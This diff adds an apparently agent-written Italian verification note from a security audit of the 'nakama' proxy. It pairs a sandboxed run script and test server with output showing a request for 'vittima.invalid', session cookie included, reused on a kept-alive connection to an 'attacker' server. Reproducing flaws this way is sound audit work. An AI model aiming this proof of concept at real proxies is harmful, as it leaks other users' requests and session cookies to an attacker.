@@ -1,0 +1,98 @@
+# Verificatore v07 — riproduzione indipendente (nakama @ 673965e)
+# Comando: NAKAMA_INCLUDE=lo /root/security-audit-skill/nakama/run-1/sandbox.sh /root/security-audit-skill/nakama/run-1/agents/v07/scratch /root/security-audit-skill/nakama/run-1/agents/v07/scratch/run.sh
+
+## run.sh
+#!/bin/bash
+S=/root/security-audit-skill/nakama/run-1/agents/v07/scratch
+cd /home/user/nakama/core && cargo build --offline --locked 2>&1 | tail -2
+cd $S
+python3 -I $S/srv.py > $S/srv.log 2>&1 &
+BIN=$(ls $S/target/debug/nakama)
+$BIN run --listen 127.0.0.1:11080 --control 127.0.0.1:11081 > $S/engine.log 2>&1 &
+sleep 4
+echo "== curl (due URL, un comando)"
+curl -sv -x http://127.0.0.1:11080 -H 'Cookie: sessione=FITTIZIA-V07' http://10.99.0.1:18080/prima http://vittima.invalid/privato 2>&1 | grep -v '^[{}] '
+echo "== controllo: sola richiesta a vittima.invalid su connessione nuova"
+curl -s -o /dev/null -w '%{http_code}\n' -x http://127.0.0.1:11080 http://vittima.invalid/privato
+sleep 1
+echo "== registro del server di prova"; cat $S/srv.log
+echo "== registro motore"; tail -5 $S/engine.log
+
+## srv.py (server di prova su 10.99.0.1:18080)
+import socket, threading, sys
+s = socket.socket(); s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+s.bind(("10.99.0.1", 18080)); s.listen(8)
+def h(c, cid):
+    n = 0; buf = b""
+    while True:
+        d = c.recv(65536)
+        if not d: break
+        buf += d
+        while b"\r\n\r\n" in buf:
+            head, buf = buf.split(b"\r\n\r\n", 1)
+            n += 1
+            print(f"[conn {cid} richiesta {n}]\n" + head.decode("latin1"), flush=True)
+            body = f"RISPOSTA-ATTACCANTE-{n}\n".encode()
+            c.sendall(b"HTTP/1.1 200 OK\r\nContent-Type: text/plain\r\nContent-Length: %d\r\nConnection: keep-alive\r\n\r\n" % len(body) + body)
+    print(f"[conn {cid} chiusa]", flush=True)
+i = 0
+while True:
+    c, _ = s.accept(); i += 1
+    threading.Thread(target=h, args=(c, i), daemon=True).start()
+
+## Output
+    Finished `dev` profile [unoptimized + debuginfo] target(s) in 0.00s
+== curl (due URL, un comando)
+*   Trying 127.0.0.1:11080...
+* Connected to 127.0.0.1 (127.0.0.1) port 11080
+> GET http://10.99.0.1:18080/prima HTTP/1.1
+> Host: 10.99.0.1:18080
+> User-Agent: curl/8.5.0
+> Accept: */*
+> Proxy-Connection: Keep-Alive
+> Cookie: sessione=FITTIZIA-V07
+> 
+< HTTP/1.1 200 OK
+< Content-Type: text/plain
+< Content-Length: 22
+< Connection: keep-alive
+< 
+* Connection #0 to host 127.0.0.1 left intact
+RISPOSTA-ATTACCANTE-1
+* Found bundle for host: 0x555a169f5c50 [serially]
+* Can not multiplex, even if we wanted to
+* Re-using existing connection with proxy 127.0.0.1
+> GET http://vittima.invalid/privato HTTP/1.1
+> Host: vittima.invalid
+> User-Agent: curl/8.5.0
+> Accept: */*
+> Proxy-Connection: Keep-Alive
+> Cookie: sessione=FITTIZIA-V07
+> 
+< HTTP/1.1 200 OK
+< Content-Type: text/plain
+< Content-Length: 22
+< Connection: keep-alive
+< 
+* Connection #0 to host 127.0.0.1 left intact
+RISPOSTA-ATTACCANTE-2
+== controllo: sola richiesta a vittima.invalid su connessione nuova
+502
+== registro del server di prova
+[conn 1 richiesta 1]
+GET /prima HTTP/1.1
+Host: 10.99.0.1:18080
+User-Agent: curl/8.5.0
+Accept: */*
+Cookie: sessione=FITTIZIA-V07
+Connection: close
+[conn 1 richiesta 2]
+GET http://vittima.invalid/privato HTTP/1.1
+Host: vittima.invalid
+User-Agent: curl/8.5.0
+Accept: */*
+Proxy-Connection: Keep-Alive
+Cookie: sessione=FITTIZIA-V07
+[conn 1 chiusa]
+== registro motore
+nakama 0.0.0: proxy su 127.0.0.1:11080 (SOCKS5 + HTTP), controllo su http://127.0.0.1:11081
